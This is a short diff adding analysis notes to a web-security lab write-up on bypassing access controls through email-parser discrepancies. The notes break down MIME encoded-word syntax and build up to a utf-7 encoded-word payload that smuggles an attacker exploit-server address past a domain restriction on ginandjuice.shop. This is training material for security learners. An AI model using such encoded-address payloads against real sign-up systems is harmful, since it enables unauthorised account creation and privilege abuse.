@@ -3,3 +3,26 @@ Lab #12 - Bypassing access controls using email address parsing discrepancies
 Target Goal - Exploit email parser discrepancy to register an account and delete the user Carlos.
 
 Analysis:
+
+ginandjuice.shop
+
+alice@ginandjuice.shop
+
+Encoded-word
+
+=?              Start of the encoded word
+iso-8859-1      Charset character encoding
+q               MIME Transfer encoding
+?=
+
+
+=?iso-8859-1?q?=61=62=63?=alice@ginandjuice.shop
+
+
+=?utf-8?q?=61=62=63?=alice@ginandjuice.shop
+
+=?utf-7?q?+AGEAYgBj-?=alice@ginandjuice.shop
+
+=?utf-7?q?attacker&AEA-exploit-0a59008f030563c3801734fc016d00f7.exploit-server.net&ACA-?=alice@ginandjuice.shop
+
+attacker@exploit-0a59008f030563c3801734fc016d00f7.exploit-server.net 
